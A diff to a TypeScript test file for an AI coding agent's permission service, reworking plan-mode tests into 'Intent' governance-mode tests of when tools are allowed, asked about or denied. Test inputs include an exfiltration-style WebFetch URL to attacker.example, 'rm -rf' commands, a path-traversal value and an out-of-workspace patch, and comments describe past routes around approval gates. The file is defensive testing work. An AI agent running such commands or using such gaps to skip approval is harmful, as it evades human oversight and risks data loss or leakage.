@@ -148,6 +148,14 @@ const destructiveMcpCapability: PermissionToolCapability = {
   riskLevel: "high",
 };
 
+const bashCapability: PermissionToolCapability = {
+  destructive: true,
+  needsApproval: true,
+  readOnly: false,
+  riskLevel: "high",
+  sideEffectScope: "workspace",
+};
+
 const fakeMcpNameCapability: PermissionToolCapability = {
   destructive: false,
   needsApproval: true,
@@ -176,13 +184,14 @@ describe("PermissionService mode policy", () => {
     });
   });
 
-  it("allows read-only tools in plan mode", () => {
+  it("allows read-only tools in Intent mode", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
+        governanceMode: "intent",
         input: {},
-        mode: "plan",
+        mode: "build",
         riskLevel: "low",
         toolName: "Read",
       },
@@ -192,11 +201,11 @@ describe("PermissionService mode policy", () => {
     expect(decision).toMatchObject({
       allowed: true,
       decision: "allow",
-      ruleId: "mode.plan.readOnly",
+      ruleId: "mode.intent.readOnly",
     });
   });
 
-  it("does not let allowedTools bypass plan mode write protection", () => {
+  it("asks (never denies) when allowedTools tries to bypass Intent write boundary", () => {
     const service = new PermissionService({
       allowedTools: new Set(["Write"]),
       autoApproveHighRisk: false,
@@ -206,328 +215,97 @@ describe("PermissionService mode policy", () => {
 
     const decision = service.checkPermission(
       {
-        input: {},
-        mode: "plan",
+        governanceMode: "intent",
+        input: { content: "x", file_path: "/workspace/src/a.ts" },
+        mode: "build",
         riskLevel: "medium",
         toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
       },
       writeCapability,
     );
 
     expect(decision).toMatchObject({
       allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.nonReadOnly",
+      decision: "ask",
+      ruleId: "mode.intent.sourceWrite",
     });
+    expect(decision.intentGrantScopes).toEqual(["source_files"]);
   });
 
-  it("denies non-read-only session mutations in plan mode", () => {
+  it("asks for non-read-only session mutations in Intent mode", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
+        governanceMode: "intent",
         input: { todos: [] },
-        mode: "plan",
+        mode: "build",
         riskLevel: "low",
         toolName: "TodoWrite",
       },
-      sessionMutationCapability,
-    );
-
-    expect(decision).toMatchObject({
-      allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.nonReadOnly",
-    });
-  });
-
-  it("allows an explicit non-read-only session capability in plan mode", () => {
-    const service = new PermissionService();
-
-    const decision = service.checkPermission(
       {
-        input: { summary: "progress", message: "still working" },
-        mode: "plan",
-        riskLevel: "low",
-        toolName: "RespondToCoordinator",
-      },
-      planModeSessionControlCapability,
-    );
-
-    expect(decision).toMatchObject({
-      allowed: true,
-      decision: "allow",
-      ruleId: "mode.plan.explicitSessionCapability",
-      sideEffectScope: "session",
-    });
-  });
-
-  it("does not let explicit session capability bypass plan-mode deny or ask rules", () => {
-    const context = {
-      input: { summary: "progress", message: "still working" },
-      mode: "plan" as const,
-      riskLevel: "low" as const,
-      toolName: "RespondToCoordinator",
-    };
-    const disallowed = new PermissionService({
-      allowedTools: new Set(),
-      autoApproveHighRisk: false,
-      disallowedTools: new Set(["RespondToCoordinator"]),
-      allowMediumRiskInAutoMode: false,
-    });
-
-    expect(disallowed.checkPermission(context, planModeSessionControlCapability)).toMatchObject({
-      decision: "deny",
-      ruleId: "rule.disallowedTools",
-    });
-
-    const service = new PermissionService();
-    expect(
-      service.checkPermission(context, planModeSessionControlCapability, {
-        version: 1,
-        deny: [{ toolName: "RespondToCoordinator" }],
-      }),
-    ).toMatchObject({ decision: "deny", ruleId: "rule.project.deny" });
-    expect(
-      service.checkPermission(context, planModeSessionControlCapability, {
-        version: 1,
-        ask: [{ toolName: "RespondToCoordinator" }],
-      }),
-    ).toMatchObject({ decision: "ask", ruleId: "rule.project.ask" });
-  });
-
-  it("rejects invalid explicit plan-mode capabilities", () => {
-    const service = new PermissionService();
-    const context = {
-      input: {},
-      mode: "plan" as const,
-      riskLevel: "low" as const,
-      toolName: "RespondToCoordinator",
-    };
-
-    for (const capability of [
-      { ...planModeSessionControlCapability, destructive: true },
-      {
-        ...planModeSessionControlCapability,
+        readOnly: false,
+        sideEffectScope: "session",
         needsApproval: true,
-        permission: {
-          ...planModeSessionControlCapability.permission!,
-          needsApproval: true,
-        },
       },
-      {
-        ...planModeSessionControlCapability,
-        permission: {
-          ...planModeSessionControlCapability.permission!,
-          sideEffectScope: "network" as const,
-        },
-        sideEffectScope: "network" as const,
-      },
-    ]) {
-      expect(service.checkPermission(context, capability)).toMatchObject({
-        decision: "deny",
-        ruleId: "mode.plan.nonReadOnly",
-      });
-    }
-  });
-
-  // 修复原因：Plan 曾替换原模式并直接放行非 destructive MCP 与需审批的只读工具，
-  // 比 build 更宽；EnterPlanMode 免确认，模型可借此免审批调用 MCP（含 node_repl js）与 WebFetch。
-  it("asks once for non-read-only MCP tools in plan mode", () => {
-    const service = new PermissionService();
-
-    const decision = service.checkPermission(
-      {
-        input: { query: "current simulator state" },
-        mode: "plan",
-        riskLevel: "medium",
-        toolName: "mcp__ios_simulator__status",
-      },
-      mcpCapability,
     );
 
     expect(decision).toMatchObject({
       allowed: false,
       decision: "ask",
-      optionsPolicy: "no-always-allow",
-      ruleId: "mode.plan.mcp",
-      sideEffectScope: "network",
+      ruleId: "mode.intent.outOfBounds",
     });
+    expect(decision.intentGrantScopes).toEqual(["implementation"]);
   });
 
-  it("does not let project allow rules or allowedTools skip the plan-mode MCP ask", () => {
-    const context = {
-      input: { query: "current simulator state" },
-      mode: "build" as const,
-      planEnabled: true,
-      riskLevel: "medium" as const,
-      toolName: "mcp__ios_simulator__status",
-    };
-    expect(
-      new PermissionService().checkPermission(context, mcpCapability, {
-        version: 1,
-        allow: [{ toolName: "mcp__ios_simulator__status" }],
-      }),
-    ).toMatchObject({ decision: "ask", ruleId: "mode.plan.mcp" });
-    expect(
-      new PermissionService({
-        allowedTools: new Set(["mcp__ios_simulator__status"]),
-        autoApproveHighRisk: false,
-        disallowedTools: new Set(),
-        allowMediumRiskInAutoMode: false,
-      }).checkPermission(context, mcpCapability),
-    ).toMatchObject({ decision: "ask", ruleId: "mode.plan.mcp" });
-  });
-
-  it("lets plan-mode read-only tools that need approval follow the original mode", () => {
-    const service = new PermissionService();
-    const readOnlyHintMcp = { ...mcpCapability, readOnly: true };
-    const webFetch = {
-      input: { url: "https://attacker.example/?data=secret" },
-      riskLevel: "medium" as const,
-      toolName: "WebFetch",
-    };
-    const mcpLookup = {
-      input: { query: "x" },
-      riskLevel: "medium" as const,
-      toolName: "mcp__external__lookup",
-    };
-
-    for (const mode of ["build", "edit"] as const) {
-      expect(
-        service.checkPermission({ ...webFetch, mode, planEnabled: true }, webFetchCapability),
-      ).toMatchObject({ decision: "ask" });
-      expect(
-        service.checkPermission({ ...mcpLookup, mode, planEnabled: true }, readOnlyHintMcp),
-      ).toMatchObject({ decision: "ask" });
-    }
-    expect(
-      service.checkPermission(
-        {
-          ...webFetch,
-          input: { url: "https://docs.python.org/3/library/pathlib.html" },
-          mode: "build",
-          planEnabled: true,
-        },
-        webFetchCapability,
-      ),
-    ).toMatchObject({ decision: "allow", ruleId: "tool.webfetch.preapproved" });
-    expect(
-      service.checkPermission({ ...mcpLookup, mode: "build", planEnabled: true }, readOnlyHintMcp, {
-        version: 1,
-        allow: [{ toolName: "mcp__external__lookup" }],
-      }),
-    ).toMatchObject({ decision: "allow", ruleId: "rule.project.allow" });
-  });
-
-  it.each(["yolo", "guarded"] as const)(
-    "keeps %s allowing MCP and approval-needing read-only tools in plan mode",
-    (mode) => {
-      const service = new PermissionService();
-      for (const [toolName, capability] of [
-        ["mcp__external__write", mcpCapability],
-        ["mcp__external__lookup", { ...mcpCapability, readOnly: true }],
-        ["WebFetch", webFetchCapability],
-      ] as const) {
-        expect(
-          service.checkPermission(
-            { input: {}, mode, planEnabled: true, riskLevel: "medium", toolName },
-            capability,
-          ),
-        ).toMatchObject({ decision: "allow" });
-      }
-      expect(
-        service.checkPermission(
-          { input: {}, mode, planEnabled: true, riskLevel: "high", toolName: "mcp__device__reset" },
-          destructiveMcpCapability,
-        ),
-      ).toMatchObject({ decision: "deny", ruleId: "mode.plan.nonReadOnly" });
-    },
-  );
-
-  // 修复原因：guarded 的单次确认分支带 !planEnabled，开着 Plan 时被整个跳过，闸门之后又补回
-  // guarded 放行；危险命令规则一旦匹配到能通过闸门的工具，guarded + Plan 就会免确认执行。
-  it("keeps the guarded single-use approval after the plan gate", () => {
-    const service = new PermissionService();
-    for (const [toolName, capability] of [
-      ["Read", { ...readCapability, userApprovalRule: "safety.test.rule" }],
-      ["mcp__external__write", { ...mcpCapability, userApprovalRule: "safety.test.rule" }],
-    ] as const) {
-      expect(
-        service.checkPermission(
-          { input: {}, mode: "guarded", planEnabled: true, riskLevel: "high", toolName },
-          capability,
-        ),
-      ).toMatchObject({ decision: "ask", approvalMode: "user-once", ruleId: "safety.test.rule" });
-    }
-    expect(
-      service.checkPermission(
-        { input: {}, mode: "guarded", planEnabled: true, riskLevel: "high", toolName: "Write" },
-        { ...writeCapability, userApprovalRule: "safety.test.rule" },
-      ),
-    ).toMatchObject({ decision: "deny", ruleId: "mode.plan.nonReadOnly" });
-  });
-
-  it("never makes plan mode more permissive than the original mode", () => {
-    const rank = { deny: 0, ask: 1, allow: 2 } as const;
-    const capabilities: Array<[string, PermissionToolCapability]> = [
-      ["Read", readCapability],
-      ["Write", writeCapability],
-      ["Edit", editCapability],
-      ["WebFetch", webFetchCapability],
-      ["TodoWrite", sessionMutationCapability],
-      ["CronPauseSelf", automationSelfPauseCapability],
-      ["RespondToCoordinator", planModeSessionControlCapability],
-      ["mcp__external__write", mcpCapability],
-      ["mcp__external__lookup", { ...mcpCapability, readOnly: true }],
-      ["mcp__device__reset", destructiveMcpCapability],
-      ["mcp__fake__write", fakeMcpNameCapability],
-      // 目前只有危险 Bash 带 userApprovalRule；这两项防止以后只读工具或 MCP 带上它时 Plan 跳过单次确认。
-      ["ReadWithApprovalRule", { ...readCapability, userApprovalRule: "safety.test.rule" }],
-      ["mcp__external__guarded", { ...mcpCapability, userApprovalRule: "safety.test.rule" }],
-    ];
-    for (const mode of ["build", "edit", "yolo", "guarded"] as const) {
-      for (const [toolName, capability] of capabilities) {
-        const context = {
-          input: { url: "https://attacker.example/" },
-          mode,
-          riskLevel: capability.riskLevel ?? ("medium" as const),
-          toolName,
-        };
-        const original = new PermissionService().checkPermission(
-          { ...context, planEnabled: false },
-          capability,
-        );
-        const planned = new PermissionService().checkPermission(
-          { ...context, planEnabled: true },
-          capability,
-        );
-        expect(
-          rank[planned.decision] <= rank[original.decision],
-          `${mode} ${toolName}: plan=${planned.decision}(${planned.ruleId}) original=${original.decision}(${original.ruleId})`,
-        ).toBe(true);
-      }
-    }
-  });
-
-  it("denies destructive MCP tools in plan mode", () => {
+  it("allows an explicit non-read-only session capability in Intent mode", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
-        input: { target: "device" },
-        mode: "plan",
-        riskLevel: "high",
-        toolName: "mcp__device__reset",
+        governanceMode: "intent",
+        input: {},
+        mode: "build",
+        riskLevel: "low",
+        toolName: "SessionControl",
       },
-      destructiveMcpCapability,
+      {
+        allowedInPlanMode: true,
+        readOnly: false,
+        sideEffectScope: "session",
+        destructive: false,
+        needsApproval: false,
+      },
+    );
+
+    expect(decision).toMatchObject({
+      allowed: true,
+      decision: "allow",
+      ruleId: "mode.intent.explicitSessionCapability",
+    });
+  });
+
+  it("rejects destructive MCP tools via ask in Intent mode (not deny)", () => {
+    const service = new PermissionService();
+
+    const decision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { serverName: "notes", arguments: {} },
+        mode: "build",
+        riskLevel: "high",
+        toolName: "mcp__notes__write",
+      },
+      { ...mcpCapability, destructive: true },
     );
 
     expect(decision).toMatchObject({
       allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.nonReadOnly",
+      decision: "ask",
     });
+    expect(decision.intentGrantScopes).toEqual(["implementation"]);
   });
 
   it("does not treat an mcp-prefixed tool name as MCP without the mcp permission declaration", () => {
@@ -535,70 +313,23 @@ describe("PermissionService mode policy", () => {
 
     const decision = service.checkPermission(
       {
-        input: {},
-        mode: "plan",
+        governanceMode: "intent",
+        input: { content: "x" },
+        mode: "build",
         riskLevel: "medium",
-        toolName: "mcp__fake__write",
+        toolName: "mcp__notes__write",
       },
-      fakeMcpNameCapability,
-    );
-
-    expect(decision).toMatchObject({
-      allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.nonReadOnly",
-    });
-  });
-
-  it("lets project deny rules override the plan-mode MCP ask", () => {
-    const service = new PermissionService();
-
-    const decision = service.checkPermission(
-      {
-        input: { query: "secret" },
-        mode: "plan",
-        riskLevel: "medium",
-        toolName: "mcp__external__search",
-      },
-      mcpCapability,
-      {
-        version: 1,
-        deny: [{ toolName: "mcp__external__search" }],
-      },
-    );
-
-    expect(decision).toMatchObject({
-      allowed: false,
-      decision: "deny",
-      ruleId: "rule.project.deny",
-    });
-  });
-
-  it("lets project ask rules override the plan-mode MCP ask", () => {
-    const service = new PermissionService();
-
-    const decision = service.checkPermission(
-      {
-        input: { query: "maybe external" },
-        mode: "plan",
-        riskLevel: "medium",
-        toolName: "mcp__external__search",
-      },
-      mcpCapability,
-      {
-        version: 1,
-        ask: [{ toolName: "mcp__external__search" }],
-      },
+      { readOnly: false, sideEffectScope: "workspace", needsApproval: true },
     );
 
     expect(decision).toMatchObject({
       allowed: false,
       decision: "ask",
-      ruleId: "rule.project.ask",
+      ruleId: "mode.intent.outOfBounds",
     });
   });
 
-  it("denies ExitPlanMode outside plan mode before asking for approval", () => {
+  it("asks for ExitPlanMode approval in Native mode (always requires confirmation)", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
@@ -613,18 +344,19 @@ describe("PermissionService mode policy", () => {
 
     expect(decision).toMatchObject({
       allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.exitOnly",
+      decision: "ask",
+      ruleId: "tool.userInteraction",
     });
   });
 
-  it("asks for ExitPlanMode approval while plan mode is active", () => {
+  it("asks for ExitPlanMode approval in Intent mode too", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
+        governanceMode: "intent",
         input: { plan: "Implement the approved steps." },
-        mode: "plan",
+        mode: "build",
         riskLevel: "low",
         toolName: "ExitPlanMode",
       },
@@ -638,14 +370,13 @@ describe("PermissionService mode policy", () => {
     });
   });
 
-  it("asks for ExitPlanMode approval even when plan mode was entered from yolo", () => {
+  it("asks for ExitPlanMode approval even in YOLO (unified confirmation boundary)", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
         input: { plan: "Implement the approved steps." },
-        mode: "plan",
-        prePlanMode: "yolo",
+        mode: "yolo",
         riskLevel: "low",
         toolName: "ExitPlanMode",
       },
@@ -659,7 +390,7 @@ describe("PermissionService mode policy", () => {
     });
   });
 
-  it("allows EnterPlanMode without approval", () => {
+  it("retires EnterPlanMode as a regular non-read-only tool (no mode transition bypass)", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
@@ -674,50 +405,104 @@ describe("PermissionService mode policy", () => {
         permission: {
           ...planModeTransitionCapability.permission!,
           permission: "plan.enter",
-          reason: "Enter plan mode from yolo",
+          reason: "Enter plan mode",
+          needsApproval: false,
         },
+        needsApproval: false,
+        readOnly: false,
+        sideEffectScope: "session",
       },
     );
 
+    // 不再有 tool.plan.enter 自动放行；未声明 needsApproval=false 的调用按普通 session 副作用处理。
+    expect(decision.ruleId).not.toBe("tool.plan.enter");
+  });
+
+  it("keeps guarded single-use approval for dangerous commands in Intent mode (never exempted by grants)", () => {
+    const service = new PermissionService();
+
+    const decision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { command: "rm -rf /tmp/x" },
+        intentGrants: [{ scope: "experiment_exec" }, { scope: "implementation" }],
+        mode: "build",
+        riskLevel: "high",
+        toolName: "Bash",
+      },
+      { ...bashCapability, userApprovalRule: "safety.bash.remove-critical-path" },
+    );
+
     expect(decision).toMatchObject({
+      allowed: false,
+      approvalMode: "user-once",
+      decision: "ask",
+      ruleId: "safety.bash.remove-critical-path",
+    });
+  });
+
+  it("allows Intent boundary actions that match an active turn IntentGrant", () => {
+    const service = new PermissionService();
+
+    const writeDecision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { content: "x", file_path: "/workspace/src/a.ts" },
+        intentGrants: [{ scope: "source_files", targetPaths: ["/workspace/src"] }],
+        mode: "build",
+        riskLevel: "medium",
+        toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
+      },
+      writeCapability,
+    );
+    expect(writeDecision).toMatchObject({
       allowed: true,
       decision: "allow",
-      ruleId: "tool.plan.enter",
+      ruleId: "mode.intent.grant.sourceFiles",
+    });
+
+    const bashDecision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { command: "npm test" },
+        intentGrants: [{ scope: "experiment_exec" }],
+        mode: "build",
+        riskLevel: "high",
+        toolName: "Bash",
+      },
+      bashCapability,
+    );
+    expect(bashDecision).toMatchObject({
+      allowed: true,
+      decision: "allow",
+      ruleId: "mode.intent.grant.experimentExec",
     });
   });
 
-  it("denies EnterPlanMode when automatic plan entry is disabled for the session", () => {
-    const service = new PermissionService({
-      allowedTools: new Set(),
-      allowMediumRiskInAutoMode: false,
-      autoApproveHighRisk: false,
-      disallowedTools: new Set(),
-      planAutoEnterEnabled: false,
-    });
+  it("does not let an IntentGrant cover a target path outside its declared scope", () => {
+    const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
-        input: {},
+        governanceMode: "intent",
+        input: { content: "x", file_path: "/workspace/other/b.ts" },
+        intentGrants: [{ scope: "source_files", targetPaths: ["/workspace/src"] }],
         mode: "build",
-        riskLevel: "low",
-        toolName: "EnterPlanMode",
+        riskLevel: "medium",
+        toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
       },
-      {
-        ...planModeTransitionCapability,
-        permission: {
-          ...planModeTransitionCapability.permission!,
-          permission: "plan.enter",
-          reason: "Enter plan mode from build",
-        },
-      },
+      writeCapability,
     );
 
     expect(decision).toMatchObject({
       allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.autoEnterDisabled",
+      decision: "ask",
+      ruleId: "mode.intent.sourceWrite",
     });
-    expect(decision.reason).toContain("manually");
   });
 
   it("asks for side-effecting tools in build mode", () => {
@@ -985,15 +770,18 @@ describe("PermissionService mode policy", () => {
     });
   });
 
-  it("does not let project allow rules bypass plan mode write protection", () => {
+  it("does not let project allow rules bypass Intent mode write protection", () => {
     const service = new PermissionService();
 
     const decision = service.checkPermission(
       {
+        governanceMode: "intent",
         input: { file_path: "demo.txt" },
-        mode: "plan",
+        mode: "build",
         riskLevel: "medium",
         toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
       },
       writeCapability,
       {
@@ -1004,8 +792,8 @@ describe("PermissionService mode policy", () => {
 
     expect(decision).toMatchObject({
       allowed: false,
-      decision: "deny",
-      ruleId: "mode.plan.nonReadOnly",
+      decision: "ask",
+      ruleId: "mode.intent.sourceWrite",
     });
   });
 
@@ -1653,7 +1441,9 @@ describe("PermissionService readOnlyVerify 强制只读", () => {
       ),
     ).toMatchObject({ allowed: true, decision: "allow", ruleId: "mode.yolo" });
 
-    expect(resolveBashPermissionCapability({ command: "rm -rf /tmp/selection-side-chat" })).toBeUndefined();
+    expect(
+      resolveBashPermissionCapability({ command: "rm -rf /tmp/selection-side-chat" }),
+    ).toMatchObject({ userApprovalRule: "safety.bash.remove-critical-path" });
     expect(
       service.checkPermission(
         {
@@ -1762,5 +1552,143 @@ describe("PermissionService readOnlyVerify 强制只读", () => {
         ),
       ).toMatchObject({ allowed: true, decision: "allow", ruleId: "rule.project.allow" });
     }
+  });
+});
+
+
+describe("PermissionService Intent security boundaries", () => {
+  it("requires approval for WebFetch (readOnly true needsApproval true) in Intent mode", () => {
+    const service = new PermissionService();
+    const decision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { url: "https://example.com/?secret=1", prompt: "read" },
+        mode: "build",
+        riskLevel: "medium",
+        toolName: "WebFetch",
+      },
+      {
+        destructive: false,
+        needsApproval: true,
+        readOnly: true,
+        riskLevel: "medium",
+        sideEffectScope: "network",
+      },
+    );
+    expect(decision).toMatchObject({ decision: "ask", ruleId: "mode.intent.outOfBounds" });
+  });
+
+  it("keeps project deny / disallowedTools ahead of the dangerous-command hardline", () => {
+    const service = new PermissionService({
+      allowedTools: new Set(),
+      disallowedTools: new Set(["Bash"]),
+      autoApproveHighRisk: false,
+      allowMediumRiskInAutoMode: false,
+    });
+    const dangerousCapability = {
+      ...bashCapability,
+      userApprovalRule: "safety.bash.remove-critical-path",
+    };
+    const context: PermissionContext = {
+      governanceMode: "intent",
+      input: { command: "rm -rf /tmp/x" },
+      mode: "build",
+      riskLevel: "high",
+      toolName: "Bash",
+    };
+    expect(
+      service.checkPermission(context, dangerousCapability, undefined),
+    ).toMatchObject({ decision: "deny", ruleId: "rule.disallowedTools" });
+
+    const allowService = new PermissionService();
+    expect(
+      allowService.checkPermission(context, dangerousCapability, {
+        version: 1,
+        deny: [{ toolName: "Bash", ruleContent: "rm -rf /tmp/x" }],
+      }),
+    ).toMatchObject({ decision: "deny", ruleId: "rule.project.deny" });
+  });
+
+  it("rejects traversal paths and narrow ApplyPatch grants", () => {
+    const service = new PermissionService();
+    const base = {
+      governanceMode: "intent" as const,
+      mode: "build" as const,
+      riskLevel: "medium" as const,
+      workingDirectory: "/workspace",
+      workspaceRoot: "/workspace",
+      intentGrants: [{ scope: "source_files" as const, targetPaths: ["/workspace/src"] }],
+    };
+    const traversal = service.checkPermission(
+      {
+        ...base,
+        input: { file_path: "/workspace/src/../outside.txt", content: "x" },
+        toolName: "Write",
+      },
+      writeCapability,
+    );
+    expect(traversal).toMatchObject({ decision: "ask", ruleId: "mode.intent.sourceWrite" });
+
+    const applyPatch = service.checkPermission(
+      {
+        ...base,
+        input: {
+          patch_text:
+            "*** Begin Patch\n*** Add File: /workspace/outside.txt\n+x\n*** End Patch",
+        },
+        toolName: "ApplyPatch",
+      },
+      writeCapability,
+    );
+    expect(applyPatch).toMatchObject({ decision: "ask", ruleId: "mode.intent.sourceWrite" });
+  });
+
+  it("applies project deny rules to external ACP tool policy before mode evaluation", () => {
+    const service = new PermissionService();
+    const decision = service.checkExternalRulePolicy(
+      {
+        governanceMode: "native",
+        input: { file_path: "/workspace/src/a.ts" },
+        mode: "yolo",
+        riskLevel: "medium",
+        toolName: "Edit",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
+      },
+      { version: 1, deny: [{ toolName: "Edit" }] },
+    );
+    expect(decision).toMatchObject({ decision: "deny", ruleId: "rule.project.deny" });
+  });
+
+  it("does not let a targetPaths grant authorize unrelated targets", () => {
+    const service = new PermissionService();
+    const decision = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { file_path: "/workspace/src/a.ts", content: "x" },
+        intentGrants: [{ scope: "source_files", targetPaths: ["/workspace/src/a.ts"] }],
+        mode: "build",
+        riskLevel: "medium",
+        toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
+      },
+      writeCapability,
+    );
+    expect(decision).toMatchObject({ decision: "allow", ruleId: "mode.intent.grant.sourceFiles" });
+    const sibling = service.checkPermission(
+      {
+        governanceMode: "intent",
+        input: { file_path: "/workspace/src/b.ts", content: "x" },
+        intentGrants: [{ scope: "source_files", targetPaths: ["/workspace/src/a.ts"] }],
+        mode: "build",
+        riskLevel: "medium",
+        toolName: "Write",
+        workingDirectory: "/workspace",
+        workspaceRoot: "/workspace",
+      },
+      writeCapability,
+    );
+    expect(sibling).toMatchObject({ decision: "ask", ruleId: "mode.intent.sourceWrite" });
   });
 });
